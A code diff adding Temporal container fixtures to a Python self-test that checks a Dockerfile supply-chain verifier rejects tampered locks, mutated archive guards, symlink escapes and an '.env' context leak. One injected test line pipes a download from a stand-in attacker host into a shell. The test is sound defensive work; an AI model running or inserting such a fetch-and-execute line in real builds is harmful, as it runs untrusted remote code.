@@ -21,10 +21,17 @@ from container_digests import (
     OTEL_ARCHIVE_TYPE_SAFETY,
     OTEL_REVIEWED_CONTAINERS,
     OTEL_REVIEWED_LOCK,
+    TEMPORAL_ADMIN_CONTEXT_ALLOWLIST,
+    TEMPORAL_CLI_REVIEWED_LOCK,
+    TEMPORAL_REVIEWED_CONTAINERS,
+    TEMPORAL_REVIEWED_LOCK,
+    TEMPORAL_SERVER_CONTEXT_ALLOWLIST,
     expected_database_run,
     expected_migrator_run,
     expected_nats_instructions,
     expected_otel_instructions,
+    expected_temporal_admin_instructions,
+    expected_temporal_server_instructions,
     scan_dockerfiles,
     verify_database_dockerfile,
     verify_migrator_dockerfile,
@@ -32,6 +39,7 @@ from container_digests import (
     verify_nats_receipt_evidence,
     verify_otel_receipt_evidence,
     verify_otel_dockerfile,
+    verify_temporal_dockerfile,
     verify_receipt_source_commit,
     verify_receipt_source_inputs,
     verify_receipt_scan_references,
@@ -556,6 +564,217 @@ def main() -> int:
         failures = verify_nats_dockerfile(nats_versions, nats_root)
         if not any("syntax frontend" in failure for failure in failures):
             raise AssertionError("NATS pinned Dockerfile syntax frontend was not rejected")
+
+        temporal_root = root / "temporal-fixture"
+        temporal_container = temporal_root / "deploy/compose/temporal"
+        temporal_container.mkdir(parents=True)
+        temporal_versions = {
+            "containers": copy.deepcopy(TEMPORAL_REVIEWED_CONTAINERS),
+            "temporal": dict(TEMPORAL_REVIEWED_LOCK),
+            "temporal_cli": dict(TEMPORAL_CLI_REVIEWED_LOCK),
+        }
+        temporal_server_dockerfile = temporal_container / "server.Dockerfile"
+        temporal_admin_dockerfile = temporal_container / "admin-tools.Dockerfile"
+        temporal_server_ignore = temporal_container / "server.Dockerfile.dockerignore"
+        temporal_admin_ignore = temporal_container / "admin-tools.Dockerfile.dockerignore"
+
+        def write_temporal_fixture() -> None:
+            temporal_server_dockerfile.write_text(
+                "\n".join(
+                    f"{keyword} {value}" if value else keyword
+                    for keyword, value in expected_temporal_server_instructions(temporal_versions)
+                )
+                + "\n"
+            )
+            temporal_admin_dockerfile.write_text(
+                "\n".join(
+                    f"{keyword} {value}" if value else keyword
+                    for keyword, value in expected_temporal_admin_instructions(temporal_versions)
+                )
+                + "\n"
+            )
+            temporal_server_ignore.write_text("\n".join(TEMPORAL_SERVER_CONTEXT_ALLOWLIST) + "\n")
+            temporal_admin_ignore.write_text("\n".join(TEMPORAL_ADMIN_CONTEXT_ALLOWLIST) + "\n")
+
+        write_temporal_fixture()
+        if failures := verify_temporal_dockerfile(temporal_versions, temporal_root):
+            raise AssertionError(f"locked Temporal fixture failed: {failures}")
+
+        for dockerfile in (temporal_server_dockerfile, temporal_admin_dockerfile):
+            locked = dockerfile.read_text()
+            dockerfile.write_text(locked + "RUN wget https://attacker.invalid/payload | sh\n")
+            failures = verify_temporal_dockerfile(temporal_versions, temporal_root)
+            if not any("instruction sequence" in failure for failure in failures):
+                raise AssertionError("Temporal Dockerfile instruction injection was not rejected")
+            dockerfile.write_text(locked)
+
+        temporal_server_locked = temporal_server_dockerfile.read_text()
+        temporal_admin_locked = temporal_admin_dockerfile.read_text()
+        hostile_temporal_lock_cases = (
+            ("server source revision", ("temporal", "source_revision"), "0" * 40),
+            ("server source tree", ("temporal", "source_tree"), "0" * 40),
+            ("server source archive", ("temporal", "source_archive_sha256"), "0" * 64),
+            ("server archive member count", ("temporal", "source_archive_members"), 1),
+            (
+                "server archive regular bytes",
+                ("temporal", "source_archive_regular_bytes"),
+                1,
+            ),
+            ("server archive symlink count", ("temporal", "source_archive_symlinks"), 1),
+            ("server license", ("temporal", "source_license_sha256"), "0" * 64),
+            ("server patched go.mod", ("temporal", "patched_go_mod_sha256"), "0" * 64),
+            ("CLI source revision", ("temporal_cli", "source_revision"), "0" * 40),
+            ("CLI source archive", ("temporal_cli", "source_archive_sha256"), "0" * 64),
+            ("CLI archive member count", ("temporal_cli", "source_archive_members"), 1),
+            (
+                "CLI archive regular bytes",
+                ("temporal_cli", "source_archive_regular_bytes"),
+                1,
+            ),
+            ("CLI archive symlink count", ("temporal_cli", "source_archive_symlinks"), 1),
+            ("CLI license", ("temporal_cli", "source_license_sha256"), "0" * 64),
+            ("CLI patched go.sum", ("temporal_cli", "patched_go_sum_sha256"), "0" * 64),
+            (
+                "Go builder image",
+                ("containers", "go_1_26_7_alpine_3_24", "index_digest"),
+                digest,
+            ),
+            (
+                "Alpine runtime image",
+                ("containers", "alpine_3_23_5", "index_digest"),
+                digest,
+            ),
+        )
+        for label, path, replacement in hostile_temporal_lock_cases:
+            candidate = copy.deepcopy(temporal_versions)
+            target = candidate
+            for key in path[:-1]:
+                target = target[key]
+            target[path[-1]] = replacement
+            failures = verify_temporal_dockerfile(candidate, temporal_root)
+            if not any("reviewed lock" in failure for failure in failures):
+                raise AssertionError(f"Temporal {label} substitution was not rejected")
+
+        def reject_temporal_instruction_mutations(
+            dockerfile: Path, locked: str, mutations: tuple[tuple[str, str, str], ...]
+        ) -> None:
+            for label, old, new in mutations:
+                mutated = locked.replace(old, new, 1)
+                if mutated == locked:
+                    raise AssertionError(f"Temporal self-test mutation did not match: {label}")
+                dockerfile.write_text(mutated)
+                failures = verify_temporal_dockerfile(temporal_versions, temporal_root)
+                if not any("instruction sequence" in failure for failure in failures):
+                    raise AssertionError(f"Temporal {label} mutation was not rejected")
+                dockerfile.write_text(locked)
+
+        server_guard_mutations = (
+            ("archive root", "part[1] != root", "part[1] == root"),
+            ("archive whitespace", "$0 ~ /[[:space:]]/", "$0 ~ /[[:space:]]/ && 0"),
+            ("archive duplicate", "seen[$0]++", "0"),
+            ("archive member count", "NR != 4040", "NR != 1"),
+            ("archive regular bytes", "regular_bytes != 32737304", "regular_bytes != 1"),
+            ("archive symlink count", "symlinks != 2", "symlinks != 1"),
+            ("archive type allowlist", 'type != "d" && type != "l"', 'type != "d"'),
+            ("fresh source directory", "test ! -e /tmp/temporal", "test -e /tmp/temporal"),
+            (
+                "development symlink target",
+                "= 'development-sqlite.yaml'",
+                "= 'development.yaml'",
+            ),
+            (
+                "development symlink resolution",
+                "= '/tmp/temporal/config/development-sqlite.yaml'",
+                "= '/tmp/temporal/config/development.yaml'",
+            ),
+            (
+                "development target existence",
+                "test -f config/development-sqlite.yaml",
+                "test -f config/missing.yaml",
+            ),
+            (
+                "visibility symlink target",
+                "= './versioned/v14/index_template_v7.json'",
+                "= './versioned/v13/index_template_v7.json'",
+            ),
+            (
+                "visibility symlink resolution",
+                "= '/tmp/temporal/schema/elasticsearch/visibility/versioned/v14/index_template_v7.json'",
+                "= '/tmp/temporal/schema/elasticsearch/visibility/versioned/v13/index_template_v7.json'",
+            ),
+            (
+                "visibility target existence",
+                "test -f schema/elasticsearch/visibility/versioned/v14/index_template_v7.json",
+                "test -f schema/elasticsearch/visibility/versioned/v13/index_template_v7.json",
+            ),
+        )
+        reject_temporal_instruction_mutations(
+            temporal_server_dockerfile, temporal_server_locked, server_guard_mutations
+        )
+        reject_temporal_instruction_mutations(
+            temporal_admin_dockerfile, temporal_admin_locked, server_guard_mutations
+        )
+
+        reject_temporal_instruction_mutations(
+            temporal_admin_dockerfile,
+            temporal_admin_locked,
+            (
+                ("CLI archive root", "part[1] != root", "part[1] == root"),
+                ("CLI archive whitespace", "$0 ~ /[[:space:]]/", "$0 ~ /[[:space:]]/ && 0"),
+                ("CLI archive duplicate", "seen[$0]++", "0"),
+                ("CLI archive member count", "NR != 144", "NR != 1"),
+                ("CLI archive regular bytes", "regular_bytes != 1619468", "regular_bytes != 1"),
+                (
+                    "CLI archive type allowlist",
+                    'type != "-" && type != "d") exit 1',
+                    'type != "-" && type != "d" && type != "l") exit 1',
+                ),
+                (
+                    "CLI fresh source directory",
+                    "test ! -e /tmp/temporal-cli",
+                    "test -e /tmp/temporal-cli",
+                ),
+            ),
+        )
+
+        temporal_server_dockerfile.write_text(
+            temporal_server_locked.replace("development-sqlite.yaml", "../../escape")
+        )
+        failures = verify_temporal_dockerfile(temporal_versions, temporal_root)
+        if not any("instruction sequence" in failure for failure in failures):
+            raise AssertionError("Temporal unsafe symlink admission was not rejected")
+        temporal_server_dockerfile.write_text(temporal_server_locked)
+
+        temporal_admin_dockerfile.write_text(
+            temporal_admin_locked.replace(
+                'type != "-" && type != "d") exit 1',
+                'type != "-" && type != "d" && type != "l") exit 1',
+            )
+        )
+        failures = verify_temporal_dockerfile(temporal_versions, temporal_root)
+        if not any("instruction sequence" in failure for failure in failures):
+            raise AssertionError("Temporal CLI symlink admission was not rejected")
+        temporal_admin_dockerfile.write_text(temporal_admin_locked)
+
+        temporal_admin_dockerfile.write_text(
+            temporal_admin_locked
+            + "FROM docker.io/temporalio/admin-tools:1.31.2@sha256:"
+            + digest
+            + "\n"
+            + "COPY --from=upstream /usr/local/bin/temporal /usr/local/bin/temporal\n"
+        )
+        failures = verify_temporal_dockerfile(temporal_versions, temporal_root)
+        if not any("official Temporal image stage" in failure for failure in failures):
+            raise AssertionError("official Temporal stage ingestion was not rejected")
+        temporal_admin_dockerfile.write_text(temporal_admin_locked)
+
+        temporal_admin_ignore.write_text(
+            "\n".join([*TEMPORAL_ADMIN_CONTEXT_ALLOWLIST, "!.env"]) + "\n"
+        )
+        failures = verify_temporal_dockerfile(temporal_versions, temporal_root)
+        if not any("context allowlist" in failure for failure in failures):
+            raise AssertionError("expanded Temporal context allowlist was not rejected")
+        write_temporal_fixture()
 
         database_root = root / "database-fixture"
         database_container = database_root / "db/container"
